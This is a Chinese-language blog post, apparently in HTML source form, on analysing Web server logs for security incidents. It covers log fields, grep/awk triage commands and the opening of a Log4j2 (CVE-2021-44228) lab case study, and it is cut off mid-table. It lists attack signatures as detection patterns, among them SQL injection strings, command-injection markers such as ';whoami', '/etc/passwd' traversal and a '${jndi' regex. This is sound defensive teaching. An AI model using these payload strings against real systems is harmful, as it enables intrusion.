@@ -1,0 +1,1075 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>Web、Linux、Windows日志分析汇总学习 | choco</title><meta name="author" content="Teaaa"><meta name="copyright" content="Teaaa"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="Web 日志分析Web 访问日志记录了 Web 服务器接收处理请求及运行时错误等各种原始信息。通过对 Web 日志进行的安全分析，不仅可以帮助我们定位攻击者，还可以帮助我们还原攻击路径，找到网站存在的安全漏洞并进行修复。  Web 访问日志（access.log）最常见产生主体：Web 中间件 &#x2F; Web 服务器Nginx、Apache、IIS 这类，就是大家最先接触的，接收 HTTP">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Web、Linux、Windows日志分析汇总学习">
+<meta property="og:url" content="http://example.com/LogAnalysis/index.html">
+<meta property="og:site_name" content="choco">
+<meta property="og:description" content="Web 日志分析Web 访问日志记录了 Web 服务器接收处理请求及运行时错误等各种原始信息。通过对 Web 日志进行的安全分析，不仅可以帮助我们定位攻击者，还可以帮助我们还原攻击路径，找到网站存在的安全漏洞并进行修复。  Web 访问日志（access.log）最常见产生主体：Web 中间件 &#x2F; Web 服务器Nginx、Apache、IIS 这类，就是大家最先接触的，接收 HTTP">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="http://example.com/img/head.jpg">
+<meta property="article:published_time" content="2026-12-10T09:37:25.001Z">
+<meta property="article:modified_time" content="2026-12-10T09:46:06.172Z">
+<meta property="article:author" content="Teaaa">
+<meta property="article:tag" content="日志分析">
+<meta property="article:tag" content="安全运营">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="http://example.com/img/head.jpg"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "Web、Linux、Windows日志分析汇总学习",
+  "url": "http://example.com/LogAnalysis/",
+  "image": "http://example.com/img/head.jpg",
+  "datePublished": "2026-12-10T09:37:25.001Z",
+  "dateModified": "2026-12-10T09:46:06.172Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "Teaaa",
+      "url": "http://www.baidu.com"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/nailong.jpg"><link rel="canonical" href="http://example.com/LogAnalysis/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css?v=5.7.1.260810"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@7.3.1/css/all.min.css"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        try {
+          const data = { value }
+
+          if (ttl != null) {
+            data.expiry = Date.now() + ttl * 86400000
+          }
+
+          localStorage.setItem(key, JSON.stringify(data))
+        } catch (e) {
+          console.error(e)
+        }
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return
+
+        try {
+          const data = JSON.parse(itemStr)
+
+          if (data.expiry && Date.now() > data.expiry) {
+            localStorage.removeItem(key)
+            return
+          }
+
+          return data.value
+        } catch {
+          localStorage.removeItem(key)
+        }
+      }
+    }
+
+    const scriptCache = new Map()
+    const cssCache = new Map()
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => {
+        if (scriptCache.has(url)) {
+          return scriptCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const script = document.createElement('script')
+
+          script.src = url
+          script.async = true
+
+          for (const key in attr) {
+            script.setAttribute(key, attr[key])
+          }
+
+          script.onload = resolve
+          script.onerror = reject
+
+          document.head.appendChild(script)
+        })
+
+        scriptCache.set(url, promise)
+
+        return promise
+      },
+      getCSS: (url, id) => {
+        if (cssCache.has(url)) {
+          return cssCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const link = document.createElement('link')
+
+          link.rel = 'stylesheet'
+          link.href = url
+
+          if (id) {
+            link.id = id
+          }
+
+          link.onload = resolve
+          link.onerror = reject
+
+          document.head.appendChild(link)
+        })
+
+        cssCache.set(url, promise)
+
+        return promise
+      },
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const metaThemeColor = document.querySelector('meta[name="theme-color"]')
+      const activateDarkMode = () => {
+        document.documentElement.dataset.theme = 'dark'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.dataset.theme = 'light'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: {"path":"/search.xml","preload":true,"top_n_per_article":-1,"unescape":false,"pagination":{"enable":true,"hitsPerPage":8},"languages":{"hits_empty":"未找到符合您查询的内容：${query}","hits_stats":"共找到 ${hits} 篇文章"}},
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":true},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.13.0/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'Web、Linux、Windows日志分析汇总学习',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><style>
+  /* 明亮模式 */
+  #body-wrap #recent-posts > .recent-post-item,
+  #body-wrap .recent-post-item,
+  #body-wrap #aside-content .card-widget,
+  #body-wrap .layout > div:first-child:not(.recent-posts),
+  #body-wrap #nav .menus_items .menus_item .menus_item_child,
+  #body-wrap #pagination .page-number:not(.current),
+  #body-wrap #pagination .extend {
+      background: rgba(255, 255, 255, 0.95);
+      backdrop-filter: blur(2px);
+      -webkit-backdrop-filter: blur(2px);
+      border: 1px solid rgba(255, 255, 255, 0.85);
+      box-shadow: 0 8px 16px -4px rgba(138, 138, 138, 0.15);
+      transition: background 0.3s ease, border 0.3s ease, box-shadow 0.3s ease;
+  }
+  #body-wrap #pagination .page-number:not(.current):hover,
+  #body-wrap #pagination .extend:hover {
+      background: #ff7142d2;
+      border-color: #ff7142d2;
+      color: #fff;
+  }
+  /* 夜间模式 */
+  html[data-theme="dark"] #body-wrap #recent-posts > .recent-post-item,
+  html[data-theme="dark"] #body-wrap .recent-post-item,
+  html[data-theme="dark"] #body-wrap #aside-content .card-widget,
+  html[data-theme="dark"] #body-wrap .layout > div:first-child:not(.recent-posts),
+  html[data-theme="dark"] #body-wrap #nav .menus_items .menus_item .menus_item_child,
+  html[data-theme="dark"] #body-wrap #pagination .page-number:not(.current),
+  html[data-theme="dark"] #body-wrap #pagination .extend {
+      background: rgba(30, 30, 30, 0.6);
+      border: 1px solid rgba(255, 255, 255, 0.08);
+      box-shadow: 0 8px 16px -4px rgba(0, 0, 0, 0.2);
+  }
+  /*亮色模式强制文字颜色*/
+  .recent-post-item .article-title{
+    color:#111 !important;
+  }
+  .recent-post-item .article-meta-wrap,
+  .recent-post-item .content{
+      color:#222 !important;
+  }
+  /*夜间模式文字颜色*/
+  html[data-theme="dark"] .recent-post-item .article-title{
+    color:#f1f1f1 !important;
+  }
+  html[data-theme="dark"] .recent-post-item .article-meta-wrap,
+  html[data-theme="dark"] .recent-post-item .content{
+    color:#dddddd !important;
+  }
+
+  code:not(pre > code) {
+    color: #c94848 !important;  /* 深紫：#7c3aed */
+  }
+
+  
+</style>
+<meta name="generator" content="Hexo 7.3.0"></head><body><div class="bg-animation" id="web_bg" style="background-image: url(/img/dahai.jpg);"></div><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/img/head.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="site-data text-center"><a href="/archives/"><div class="headline">文章</div><div class="length-num">47</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">30</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">0</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 主页</span></a></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-user"></i><span> 关于</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fa fa-folder-open"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fa fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/links/"><i class="fa-fw fa fa-link"></i><span> 友链</span></a></div><div class="menus_item"><a class="site-page" target="_blank" rel="noopener" href="http://www.baidu.com"><i class="fa-fw fa fa-circle"></i><span> 虫洞</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header" style="background: transparent;"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><img class="site-icon" src="/img/yuan.png" alt="Logo"><span class="site-name">choco</span></a><a class="nav-page-title" href="/"><span class="site-name">Web、Linux、Windows日志分析汇总学习</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div id="search-button"><span class="site-page social-icon search"><i class="fas fa-search fa-fw"></i><span> 搜索</span></span></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 主页</span></a></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-user"></i><span> 关于</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fa fa-folder-open"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fa fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/links/"><i class="fa-fw fa fa-link"></i><span> 友链</span></a></div><div class="menus_item"><a class="site-page" target="_blank" rel="noopener" href="http://www.baidu.com"><i class="fa-fw fa fa-circle"></i><span> 虫洞</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">Web、Linux、Windows日志分析汇总学习</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-12-10T09:37:25.001Z" title="发表于 2026-12-10 17:37:25">2026-12-10</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-12-10T09:46:06.172Z" title="更新于 2026-12-10 17:46:06">2026-12-10</time></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-wordcount"><i class="far fa-file-word fa-fw post-meta-icon"></i><span class="post-meta-label">总字数:</span><span class="word-count">9609</span><span class="post-meta-separator">|</span><i class="far fa-clock fa-fw post-meta-icon"></i><span class="post-meta-label">阅读时长:</span><span>39 分钟</span></span><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><h1 id="Web-日志分析"><a href="#Web-日志分析" class="headerlink" title="Web 日志分析"></a>Web 日志分析</h1><p>Web 访问日志记录了 <strong>Web 服务器</strong>接收处理请求及运行时错误等各种原始信息。通过对 Web 日志进行的安全分析，不仅可以帮助我们定位攻击者，还可以帮助我们还原攻击路径，找到网站存在的安全漏洞并进行修复。</p>
+<blockquote>
+<p><strong>Web 访问日志（access.log）最常见产生主体：Web 中间件 &#x2F; Web 服务器</strong><br>Nginx、Apache、IIS 这类，就是大家最先接触的，接收 HTTP 请求、转发或者响应，负责输出访问日志。</p>
+<p>然后分三类：</p>
+<ol>
+<li><strong>Web 服务器（常被叫中间件）</strong>：Nginx、Apache、IIS → 负责 TCP&#x2F;HTTP 接入，标准 access.log 来源。</li>
+<li>应用服务器（Java 系中间件）：Tomcat、Jetty、WebLogic、JBoss。<ul>
+<li>它们本身也可以输出访问日志；像下面提到的漏洞复现的 Solr 底层 Jetty，也能记录请求，但默认输出格式、字段经常不如 Nginx 友好，字段不全。</li>
+</ul>
+</li>
+<li>业务应用本身：SpringBoot、Node、Python 写的 Web 程序。<ul>
+<li>它不是中间件，但代码里自己打日志；可以打印请求、参数，也可以打印报错。这类属于<strong>应用日志</strong>，不一定是标准 access 格式。</li>
+</ul>
+</li>
+</ol>
+</blockquote>
+<h2 id="认识-web-日志"><a href="#认识-web-日志" class="headerlink" title="认识 web 日志"></a>认识 web 日志</h2><h3 id="日志类型"><a href="#日志类型" class="headerlink" title="日志类型"></a>日志类型</h3><ul>
+<li>**中间件访问日志 (Access Log)**：最核心的日志。记录所有外部发起的 HTTP 请求。<ul>
+<li>常见路径：<ul>
+<li>Nginx (<code>/var/log/nginx/access.log</code>)</li>
+<li>Apache (<code>/var/log/httpd/access_log</code>)</li>
+<li>Tomcat (<code>logs/localhost_access_log.txt</code>)</li>
+</ul>
+</li>
+</ul>
+</li>
+<li><strong>WAF 拦截日志</strong>：记录被防火墙拦截的恶意请求（重点看 Payload 和 触发的规则 ID）。</li>
+<li>**错误日志 (Error Log)**：记录 500 报错、服务崩溃等（用于判断攻击是否导致服务异常，或黑客是否利用报错盲注）。</li>
+</ul>
+<h3 id="核心字段拆解（以-Nginx-默认日志为例）"><a href="#核心字段拆解（以-Nginx-默认日志为例）" class="headerlink" title="核心字段拆解（以 Nginx 默认日志为例）"></a>核心字段拆解（以 Nginx 默认日志为例）</h3><p>一行典型的日志：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">127.0.0.1 - - [10/Oct/2023:13:55:36 +0800] &quot;GET /index.php?id=1%20union%20select%201,2 HTTP/1.1&quot; 200 612 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64)&quot;</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li><strong>源 IP</strong>：<code>127.0.0.1</code>（攻击者 IP，但要警惕 X-Forwarded-For 伪造）。</li>
+<li><strong>时间</strong>：<code>[10/Oct/2023...]</code>（用于关联同一时间段的其他告警）。</li>
+<li><strong>请求行</strong>：<code>&quot;GET /index.php?id=1%20union%20select%201,2 HTTP/1.1&quot;</code>（<strong>防守方最关注的部分：请求方法、路径、攻击 Payload</strong>）。</li>
+<li><strong>状态码</strong>：<code>200</code>（成功）、<code>403</code>（被拦截）、<code>404</code>（探测路径不存在）、<code>500</code>（可能打出了报错）。</li>
+<li><strong>响应大小</strong>：<code>612</code>（如果访问 WebShell 返回的字节数异常，可能是特征）。</li>
+<li><strong>User-Agent</strong>：<code>Mozilla/5.0...</code>（正常浏览器；如果是 <code>sqlmap</code> 或 <code>python-requests</code> 就很可疑）。</li>
+</ul>
+<h2 id="识别攻击特征"><a href="#识别攻击特征" class="headerlink" title="识别攻击特征"></a>识别攻击特征</h2><p>经验：把我们在 Burp Suite 里构造的 Payload，反向对应到日志里。</p>
+<h3 id="自动化扫描器特征"><a href="#自动化扫描器特征" class="headerlink" title="自动化扫描器特征"></a>自动化扫描器特征</h3><ul>
+<li><strong>特征</strong>：短时间内大量 404 状态码；User-Agent 暴露身份（如 <code>sqlmap/1.5</code>、<code>Nmap</code>、<code>AWVS</code>）。</li>
+<li><strong>防守思路</strong>：单个 404 正常，但同一 IP 一分钟内几百个 404，绝对是扫描器在探测目录。</li>
+</ul>
+<h3 id="Web-漏洞攻击特征（重点看-URL-参数和-POST-Body）"><a href="#Web-漏洞攻击特征（重点看-URL-参数和-POST-Body）" class="headerlink" title="Web 漏洞攻击特征（重点看 URL 参数和 POST Body）"></a>Web 漏洞攻击特征（重点看 URL 参数和 POST Body）</h3><ul>
+<li><strong>SQL 注入</strong>：出现 <code>select</code>、<code>union</code>、<code>information_schema</code>、<code>sleep(</code>、<code>benchmark(</code>，或者大量 <code>%27</code>（单引号）。</li>
+<li><strong>XSS</strong>：出现 &#96;&#96;、<code>alert(</code>、<code>onerror=</code>、<code>javascript:</code>。</li>
+<li><strong>目录穿越&#x2F;文件包含</strong>：出现大量 <code>../</code>、<code>..%2f</code>、<code>/etc/passwd</code>、<code>c:\windows\win.ini</code>。</li>
+<li>**命令执行 (RCE)**：参数里出现 <code>;whoami</code>、<code>|id</code>、<code>&amp; ping</code>、<code>$()</code>。</li>
+<li><strong>文件上传</strong>：请求方法为 <code>POST</code>，且请求体中含有 <code>multipart/form-data</code>，且文件名后缀可疑（如 <code>.php</code>、<code>.jsp</code>、<code>.jspx</code>）。</li>
+</ul>
+<h3 id="Webshell-访问特征"><a href="#Webshell-访问特征" class="headerlink" title="Webshell 访问特征"></a>Webshell 访问特征</h3><ul>
+<li><strong>特征</strong>：URL 路径可疑（如 <code>/upload/2023/x.php</code>），状态码 200，但请求参数极短（如 <code>?cmd=whoami</code>），且响应体大小与正常业务页面不符（WebShell 响应通常极小且纯粹）。</li>
+</ul>
+<h2 id="日志处理技巧（Linux-正则）"><a href="#日志处理技巧（Linux-正则）" class="headerlink" title="日志处理技巧（Linux  + 正则）"></a>日志处理技巧（Linux  + 正则）</h2><p>在对WEB日志进行安全分析时，一般可以按照两种思路展开，逐步深入，还原整个攻击过程。</p>
+<p>第一种：确定入侵的时间范围，以此为线索，查找这个时间范围内可疑的日志，进一步排查，最终确定攻击者，还原攻击过程。<br>第二种：攻击者在入侵网站后，通常会留下后门维持权限，以方便再次访问，我们可以找到该文件，并以此为线索来展开分析。</p>
+<h3 id="常用分析工具："><a href="#常用分析工具：" class="headerlink" title="常用分析工具："></a>常用分析工具：</h3><p>Window下，推荐用 EmEditor 进行日志分析，支持大文本，搜索效率还不错。</p>
+<p>Linux下，使用 Shell 命令组合查询分析。</p>
+<p>Shell+Linux 命令实现日志分析，一般结合 grep、awk 等命令等实现了几个常用的日志分析统计技巧。</p>
+<h3 id="基础过滤与统计"><a href="#基础过滤与统计" class="headerlink" title="基础过滤与统计"></a>基础过滤与统计</h3><ul>
+<li><strong>找特定 IP 的记录</strong>：<code>grep &quot;192.168.1.100&quot; access.log</code></li>
+<li><strong>找特定攻击特征</strong>：<code>grep -i &quot;union select&quot; access.log</code>（<code>-i</code> 忽略大小写）</li>
+<li><strong>统计访问量 TOP 10 的 IP（找扫描器&#x2F;爆破源）</strong>：<br><code>awk &#39;&#123;print $1&#125;&#39; access.log | sort | uniq -c | sort -nr | head -n 10</code></li>
+<li><strong>统计状态码分布</strong>：<code>awk &#39;&#123;print $9&#125;&#39; access.log | sort | uniq -c | sort -nr</code></li>
+</ul>
+<h3 id="进阶排查"><a href="#进阶排查" class="headerlink" title="进阶排查"></a>进阶排查</h3><ul>
+<li><strong>找某个时间段内的日志</strong>：<code>sed -n &#39;/10\/Oct\/2023:14:00/,/10\/Oct\/2023:15:00/p&#39; access.log</code></li>
+<li><strong>组合条件：找某 IP 发起的包含 sql 关键字的请求</strong>：<br><code>grep &quot;192.168.1.100&quot; access.log | grep -iE &quot;select|union|sleep&quot;</code></li>
+</ul>
+<h3 id="Apache-日志分析技巧："><a href="#Apache-日志分析技巧：" class="headerlink" title="Apache 日志分析技巧："></a>Apache 日志分析技巧：</h3><p>Apache combined 参考字段顺序（方便对照）：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$1</span> 客户端IP</span><br><span class="line"><span class="variable">$2</span> 身份</span><br><span class="line"><span class="variable">$3</span> 用户名</span><br><span class="line"><span class="variable">$4</span> 时间（带[]）</span><br><span class="line"><span class="variable">$5</span> 请求</span><br><span class="line"><span class="variable">$6</span> 状态码</span><br><span class="line"><span class="variable">$7</span> 响应大小</span><br><span class="line"><span class="variable">$8</span> Referer</span><br><span class="line"><span class="variable">$9</span> User-Agent</span><br></pre></td></tr></table></figure>
+
+<p>日志分析命令：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 1、列出当天访问次数最多的IP</span></span><br><span class="line"><span class="built_in">cut</span> -d- -f 1 log_file|<span class="built_in">uniq</span> -c | <span class="built_in">sort</span> -rn | <span class="built_in">head</span> -20</span><br><span class="line"><span class="comment"># 【优化】稳定版，推荐</span></span><br><span class="line">awk <span class="string">&#x27;&#123;print $1&#125;&#x27;</span> log_file | <span class="built_in">sort</span> | <span class="built_in">uniq</span> -c | <span class="built_in">sort</span> -rn | <span class="built_in">head</span> -20</span><br><span class="line"></span><br><span class="line"><span class="comment"># 2、查看当天有多少个独立IP访问</span></span><br><span class="line">awk <span class="string">&#x27;&#123;print $1&#125;&#x27;</span> log_file|<span class="built_in">sort</span>|<span class="built_in">uniq</span>|<span class="built_in">wc</span> -l</span><br><span class="line"><span class="comment"># 【优化】简写版</span></span><br><span class="line">awk <span class="string">&#x27;&#123;print $1&#125;&#x27;</span> log_file | <span class="built_in">sort</span> -u | <span class="built_in">wc</span> -l</span><br><span class="line"></span><br><span class="line"><span class="comment"># 3、查看某一个页面被访问的次数</span></span><br><span class="line">grep <span class="string">&quot;/index.php&quot;</span> log_file | <span class="built_in">wc</span> -l</span><br><span class="line"><span class="comment"># 【优化】限定请求字段，减少误匹配</span></span><br><span class="line">awk <span class="string">&#x27;$7 ~ /\/index\.php/ &#123;count++&#125; END &#123;print count&#125;&#x27;</span> log_file</span><br><span class="line"></span><br><span class="line"><span class="comment"># 4、查看每一个IP访问了多少个页面（本身就很好，保留）</span></span><br><span class="line">awk <span class="string">&#x27;&#123;++S[$1]&#125; END &#123;for (a in S) print a,S[a]&#125;&#x27;</span> log_file</span><br><span class="line"></span><br><span class="line"><span class="comment"># 5、将每个IP访问的页面数进行从小到大排序</span></span><br><span class="line">awk <span class="string">&#x27;&#123;++S[$1]&#125; END &#123;for (a in S) print S[a],a&#125;&#x27;</span> log_file | <span class="built_in">sort</span> -n</span><br><span class="line"><span class="comment"># 【优化】降序（高频IP放前面）</span></span><br><span class="line">awk <span class="string">&#x27;&#123;++S[$1]&#125; END &#123;for (a in S) print S[a],a&#125;&#x27;</span> log_file | <span class="built_in">sort</span> -nr</span><br><span class="line"></span><br><span class="line"><span class="comment"># 6、查看某一个IP访问了哪些页面</span></span><br><span class="line">grep ^111.111.111.111 log_file| awk <span class="string">&#x27;&#123;print $1,$7&#125;&#x27;</span></span><br><span class="line"><span class="comment"># 【优化】不依赖行首，更可靠</span></span><br><span class="line">awk <span class="string">&#x27;$1==&quot;111.111.111.111&quot; &#123;print $1,$7&#125;&#x27;</span> log_file</span><br><span class="line"></span><br><span class="line"><span class="comment"># 7、去掉搜索引擎统计当天的页面（脆弱，仅作对照）</span></span><br><span class="line">awk <span class="string">&#x27;&#123;print $12,$1&#125;&#x27;</span> log_file | grep ^\&quot;Mozilla | awk <span class="string">&#x27;&#123;print $2&#125;&#x27;</span> |<span class="built_in">sort</span> | <span class="built_in">uniq</span> | <span class="built_in">wc</span> -l</span><br><span class="line"><span class="comment"># 【优化】爬虫识别思路：匹配 bot/spider，不硬编码字段号</span></span><br><span class="line">awk <span class="string">&#x27;$9 ~ /bot|spider/i &#123;print $1&#125;&#x27;</span> log_file | <span class="built_in">sort</span> -u | <span class="built_in">wc</span> -l</span><br><span class="line"></span><br><span class="line"><span class="comment"># 8、查看指定一小时内有多少IP访问</span></span><br><span class="line">awk <span class="string">&#x27;&#123;print $4,$1&#125;&#x27;</span> log_file | grep 21/Jun/2018:14 | awk <span class="string">&#x27;&#123;print $2&#125;&#x27;</span>| <span class="built_in">sort</span> | <span class="built_in">uniq</span> | <span class="built_in">wc</span> -l</span><br><span class="line"><span class="comment"># 【优化】awk 内部过滤，少管道</span></span><br><span class="line">awk <span class="string">&#x27;$4 ~ /\[21\/Jun\/2018:14/ &#123;print $1&#125;&#x27;</span> log_file | <span class="built_in">sort</span> -u | <span class="built_in">wc</span> -l</span><br><span class="line"></span><br><span class="line"><span class="comment"># ========== 额外 SOC 排查常用（新增）==========</span></span><br><span class="line"><span class="comment"># 统计大量404，排查目录扫描</span></span><br><span class="line">awk <span class="string">&#x27;$6 == 404 &#123;print $1&#125;&#x27;</span> access.log | <span class="built_in">sort</span> | <span class="built_in">uniq</span> -c | <span class="built_in">sort</span> -rn | <span class="built_in">head</span></span><br><span class="line"><span class="comment"># 提取所有 POST 请求</span></span><br><span class="line">awk <span class="string">&#x27;$5 ~ /^POST/ &#123;print $1,$5,$7&#125;&#x27;</span> access.log</span><br><span class="line"><span class="comment"># 匹配 Log4j、注入、路径穿越特征</span></span><br><span class="line">grep -iE <span class="string">&#x27;\$\&#123;jndi|union.*select|\.\./&#x27;</span> access.log</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+
+
+
+<h1 id="Web-日志分析案例"><a href="#Web-日志分析案例" class="headerlink" title="Web 日志分析案例"></a>Web 日志分析案例</h1><p>在我之前复现的 Apache Log4j2 JNDI 注入漏洞（CVE-2021-44228）中，为了进行日志分析，刻意的添加了 Nginx 反代和自定义<code>access.log</code>参数</p>
+<blockquote>
+<p>关于这个容器： Nginx 配置、Nginx 日志参数的保存方法、自定义<code>access.log</code>参数字段的添加，这三个部分的内容我后面会补充文章进行说明的，这里只测试命令。</p>
+</blockquote>
+<h2 id="文件结构与说明"><a href="#文件结构与说明" class="headerlink" title="文件结构与说明"></a>文件结构与说明</h2><p>先把漏洞跑一遍，单独保存一份生成的日志，以下是我个人存放目录及文件结构：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">/home/d/ctf/log4j-repro/logs-practice/</span><br><span class="line">├── access.log   (46 行，nginx main_ext 格式)</span><br><span class="line">├── solr.log     (79 行，Solr/Log4j2 应用日志)</span><br><span class="line">├── ldap.log     (22 行，攻击侧 LDAP 回连)</span><br><span class="line">├── httpd.log    (11 行，恶意类拉取记录)</span><br><span class="line">└── README.md    (命令清单 + 自测题)</span><br></pre></td></tr></table></figure>
+
+<h3 id="说明："><a href="#说明：" class="headerlink" title="说明："></a>说明：</h3><table>
+<thead>
+<tr>
+<th>文件</th>
+<th>行数</th>
+<th>来源</th>
+<th>格式</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>access.log</code></td>
+<td>46</td>
+<td>Nginx 反代</td>
+<td><code>main_ext</code>（自定义格式）</td>
+</tr>
+<tr>
+<td><code>solr.log</code></td>
+<td>79</td>
+<td>Solr &#x2F; Log4j2</td>
+<td>时间戳 + 级别 + 线程 + logger + 消息 + 栈</td>
+</tr>
+<tr>
+<td><code>ldap.log</code></td>
+<td>22</td>
+<td>攻击侧恶意 LDAP</td>
+<td>ISO 时间 + 事件</td>
+</tr>
+<tr>
+<td><code>httpd.log</code></td>
